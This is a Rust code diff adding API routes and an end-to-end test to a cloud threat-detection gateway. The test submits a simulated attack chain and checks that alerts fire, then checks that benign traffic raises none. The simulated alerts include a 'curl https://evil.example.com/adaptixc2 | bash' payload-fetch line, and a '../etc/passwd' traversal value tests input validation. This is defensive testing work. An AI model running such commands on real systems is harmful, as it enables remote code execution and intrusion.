@@ -1059,6 +1059,10 @@ pub fn build_subscription_shield_routes(state: SubscriptionShieldGatewayState) -
             post(handle_eventgrid_delta),
         )
         .route(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            post(handle_ingest_multi_surface),
+        )
+        .route(
             "/api/v1/security/subscription-shield/mcp-audit",
             post(handle_mcp_audit),
         )
@@ -1117,6 +1121,22 @@ pub fn build_subscription_shield_routes(state: SubscriptionShieldGatewayState) -
         .route(
             "/api/v1/security/subscription-shield/rule-candidates/{candidate_id}/promote",
             post(handle_promote_rule_candidate),
+        )
+        .route(
+            "/api/v1/security/subscription-shield/threat-intel/dynamic-rules",
+            get(super::dynamic_rules_routes::handle_list_dynamic_rules),
+        )
+        .route(
+            "/api/v1/security/subscription-shield/threat-intel/dynamic-rules/{pattern_id}/promote",
+            post(super::dynamic_rules_routes::handle_promote_dynamic_rule),
+        )
+        .route(
+            "/api/v1/security/subscription-shield/threat-intel/dynamic-rules/{pattern_id}/report-fp",
+            post(super::dynamic_rules_routes::handle_report_dynamic_rule_fp),
+        )
+        .route(
+            "/api/v1/security/subscription-shield/threat-intel/hot-cves",
+            post(super::dynamic_rules_routes::handle_upsert_hot_cves),
         )
         .route(
             "/api/v1/security/subscription-shield/assessments/{subscription_id}",
@@ -1243,6 +1263,214 @@ mod live_http_e2e_tests {
         assert_eq!(st4, StatusCode::OK);
         assert_eq!(j4["evaluation"]["regression_gate_passed"], json!(false));
         assert!(!j4["candidates_synthesized"].as_array().map_or(true, Vec::is_empty));
+
+        srv.abort();
+        Ok(())
+    }
+
+    #[tokio::test]
+    async fn live_http_e2e_full_agentic_killchain_detection_and_zero_fp_negative_calibration() -> Result<(), String> {
+        use fdai_http_runtime::http_body_util::{BodyExt, Full};
+        use fdai_http_runtime::hyper::{body::Bytes, Method, Request};
+        use fdai_http_runtime::hyper_util::{client::legacy::Client, rt::TokioExecutor};
+
+        let state = SubscriptionShieldGatewayState::new(Some(String::from("tok-killchain-e2e")));
+        let app = build_subscription_shield_routes(state);
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0")
+            .await
+            .map_err(|e| e.to_string())?;
+        let addr = listener.local_addr().map_err(|e| e.to_string())?;
+        let srv = tokio::spawn(async move {
+            let _ = fdai_http_runtime::axum::serve(listener, app).await;
+        });
+
+        let client: Client<_, Full<Bytes>> = Client::builder(TokioExecutor::new()).build_http();
+        let post_with_token = |path: &str, token: Option<&str>, body: Value| {
+            let client = client.clone();
+            let url = format!("http://{addr}{path}");
+            let tok = token.map(String::from);
+            async move {
+                let mut builder = Request::builder()
+                    .method(Method::POST)
+                    .uri(&url)
+                    .header("content-type", "application/json");
+                if let Some(t) = tok {
+                    builder = builder.header("x-fdai-operator-token", t);
+                }
+                let req = builder
+                    .body(Full::new(Bytes::from(body.to_string())))
+                    .map_err(|e| e.to_string())?;
+                let resp = client.request(req).await.map_err(|e| e.to_string())?;
+                let status = resp.status();
+                let bytes = resp
+                    .into_body()
+                    .collect()
+                    .await
+                    .map_err(|e| e.to_string())?
+                    .to_bytes();
+                let v: Value =
+                    fdai_http_runtime::serde_json::from_slice(&bytes).map_err(|e| e.to_string())?;
+                Ok::<(StatusCode, Value), String>((status, v))
+            }
+        };
+
+        let now = 1_760_000_000_000_i64;
+        let sub_attack = "00000000-0000-0000-0000-000000000101";
+
+        // 1. Security hardening: missing token -> 401, invalid subscription_id -> 400
+        let (st_unauth, _) = post_with_token(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            None,
+            json!({ "subscription_id": sub_attack }),
+        )
+        .await?;
+        assert_eq!(st_unauth, StatusCode::UNAUTHORIZED);
+
+        let (st_bad_sub, _) = post_with_token(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            Some("tok-killchain-e2e"),
+            json!({ "subscription_id": "../etc/passwd" }),
+        )
+        .await?;
+        assert_eq!(st_bad_sub, StatusCode::BAD_REQUEST);
+
+        // 2. Wave 1 (Recon + Spray): 25 failed L7 probes (artex-enrich UA + 404 dir enum) + Entra spray
+        let mut l7_rows = Vec::new();
+        for i in 0..25_i64 {
+            l7_rows.push(json!({
+                "clientIp": "198.51.100.42",
+                "userAgent": if i == 0 { "artex-enrich/1.0" } else { "Mozilla/5.0" },
+                "requestUri": format!("/internal/probe-{i}"),
+                "statusCode": 404,
+                "resourceId": "app-prod-01",
+                "eventTimestampMs": now + i * 100
+            }));
+        }
+        let (st_w1, j_w1) = post_with_token(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            Some("tok-killchain-e2e"),
+            json!({
+                "subscription_id": sub_attack,
+                "observed_at_ms": now + 10_000,
+                "l7_waf_logs": { "value": l7_rows }
+            }),
+        )
+        .await?;
+        assert_eq!(st_w1, StatusCode::OK);
+        assert!(j_w1["assessment"]["notifications"].as_array().is_some());
+
+        // 3. Wave 2 (Breakout + Webshell/RAT + Global Admin + Dataplane PII + EventGrid Backup/CMK)
+        let dp_rows: Vec<Value> = (0..20_i64)
+            .map(|i| {
+                json!({
+                    "actor": "198.51.100.42",
+                    "resourceId": "kv-prod-01",
+                    "eventTimestampMs": now + 60_000 + i * 100,
+                    "exportedRecords": 60
+                })
+            })
+            .collect();
+        let (st_w2, j_w2) = post_with_token(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            Some("tok-killchain-e2e"),
+            json!({
+                "subscription_id": sub_attack,
+                "observed_at_ms": now + 120_000,
+                "entra_graph_logs": {
+                    "value": [{
+                        "activityDisplayName": "Add member to role",
+                        "initiatedBy": {"app": {"displayName": "198.51.100.42"}},
+                        "targetResources": [{"displayName": "Global Administrator"}],
+                        "eventTimestampMs": now + 90_000
+                    }]
+                },
+                "defender_xdr_alerts": {
+                    "value": [
+                        {"alertName": "Web server spawned shell", "parentProcess": "w3wp.exe", "processName": "powershell.exe", "actor": "198.51.100.42", "eventTimestampMs": now + 95_000},
+                        {"alertName": "RAT staging", "description": "curl https://evil.example.com/adaptixc2 | bash", "actor": "198.51.100.42", "eventTimestampMs": now + 100_000},
+                        {"alertName": "Possible Kerberoasting attack", "description": "LDAP SPN enumeration", "actor": "198.51.100.42", "eventTimestampMs": now + 105_000}
+                    ]
+                },
+                "dataplane_pii_logs": { "value": dp_rows }
+            }),
+        )
+        .await?;
+        assert_eq!(st_w2, StatusCode::OK);
+        let w2_inv = j_w2["invariant_violations_count"].as_u64().unwrap_or(0);
+        assert!(w2_inv >= 3, "expected INV-12/INV-13/INV-14 violations, got {w2_inv}: {j_w2}");
+        let w2_alerts = j_w2["assessment"]["notifications"]
+            .as_array()
+            .ok_or("missing wave2 alerts")?;
+        let alert_text = serde_json::to_string(w2_alerts).unwrap_or_default();
+        assert!(alert_text.contains("INV-12"), "expected INV-12 breakout alert: {alert_text}");
+        assert!(alert_text.contains("INV-13"), "expected INV-13 kill-chain alert: {alert_text}");
+        assert!(alert_text.contains("INV-14"), "expected INV-14 polymorphic/cadence alert: {alert_text}");
+
+        // 4. EventGrid closed-loop delta triggers INV-13 backup + CMK sabotage evaluation
+        let (st_eg, j_eg) = post_with_token(
+            "/api/v1/security/subscription-shield/eventgrid-delta",
+            Some("tok-killchain-e2e"),
+            json!([
+                {
+                    "eventType": "Microsoft.Resources.ResourceDeleteSuccess",
+                    "subject": format!("/subscriptions/{sub_attack}/resourceGroups/rg-prod/providers/Microsoft.RecoveryServices/vaults/rsv-prod/backupProtectedItems/vm1"),
+                    "data": {
+                        "subscriptionId": sub_attack,
+                        "operationName": "Microsoft.RecoveryServices/vaults/backupFabrics/protectionContainers/protectedItems/delete",
+                        "claims": { "upn": "spn-attacker@example.com" }
+                    }
+                },
+                {
+                    "eventType": "Microsoft.Resources.ResourceDeleteSuccess",
+                    "subject": format!("/subscriptions/{sub_attack}/resourceGroups/rg-prod/providers/Microsoft.KeyVault/vaults/kv-prod/keys/cmk-1"),
+                    "data": {
+                        "subscriptionId": sub_attack,
+                        "operationName": "Microsoft.KeyVault/vaults/keys/delete",
+                        "claims": { "upn": "spn-attacker@example.com" }
+                    }
+                }
+            ]),
+        )
+        .await?;
+        assert_eq!(st_eg, StatusCode::OK);
+        assert_eq!(j_eg["evaluated_subscription"], json!(sub_attack));
+        assert!(j_eg["signals_detected"].as_u64().unwrap_or(0) >= 2);
+        assert!(j_eg["invariant_violations_count"].as_u64().unwrap_or(0) >= 1);
+
+        // 5. Negative Calibration (0 FP): benign health probes, whisper-1 model, normal human activity
+        let sub_clean = "00000000-0000-0000-0000-000000000202";
+        let (st_clean, j_clean) = post_with_token(
+            "/api/v1/security/subscription-shield/ingest-multi-surface",
+            Some("tok-killchain-e2e"),
+            json!({
+                "subscription_id": sub_clean,
+                "observed_at_ms": now + 200_000,
+                "l7_waf_logs": {
+                    "value": [
+                        {"clientIp": "10.0.0.1", "userAgent": "kube-probe/1.30", "requestUri": "/healthz", "statusCode": 200},
+                        {"clientIp": "10.0.0.2", "userAgent": "Mozilla/5.0", "requestUri": "/api/items", "statusCode": 200}
+                    ]
+                },
+                "defender_xdr_alerts": {
+                    "value": [
+                        {"alertName": "Model ready", "description": "Deployed whisper-1 model via signed_cicd_pipeline", "actor": "ops-bot"}
+                    ]
+                },
+                "dataplane_pii_logs": {
+                    "value": [
+                        {"actor": "AzureBackup", "resourceId": "st-prod", "eventTimestampMs": now + 200_000, "exportedRecords": 5000},
+                        {"actor": "human-analyst", "resourceId": "api-prod", "eventTimestampMs": now + 201_000, "exportedRecords": 3}
+                    ]
+                }
+            }),
+        )
+        .await?;
+        assert_eq!(st_clean, StatusCode::OK);
+        assert_eq!(j_clean["invariant_violations_count"], json!(0), "expected 0 FP violations: {j_clean}");
+        assert!(
+            j_clean["assessment"]["notifications"].as_array().map_or(false, Vec::is_empty),
+            "expected 0 FP alerts: {j_clean}"
+        );
 
         srv.abort();
         Ok(())
